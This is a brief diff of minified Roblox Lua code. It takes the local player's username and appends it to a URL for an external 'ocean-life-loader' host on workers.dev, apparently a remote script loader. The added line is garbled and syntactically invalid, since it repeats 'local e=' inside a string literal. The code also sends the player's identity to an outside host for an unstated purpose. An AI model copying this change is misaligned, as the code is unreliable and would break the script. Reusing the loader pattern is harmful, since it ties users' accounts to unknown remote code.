@@ -2,7 +2,7 @@ local a=game:GetService("Players")
 local b=game:GetService("TweenService")
 local c=a.LocalPlayer or a.PlayerAdded:Wait()
 local d=c.Name
-local e="ocean-life-loader.cadn-gta.workers.dev/?username="..d
+local e="local e="https://".."ocean-life-loader.cadn-gta.workers.dev/?username="..d
 
 local function f()
 local g=c:WaitForChild("PlayerGui")
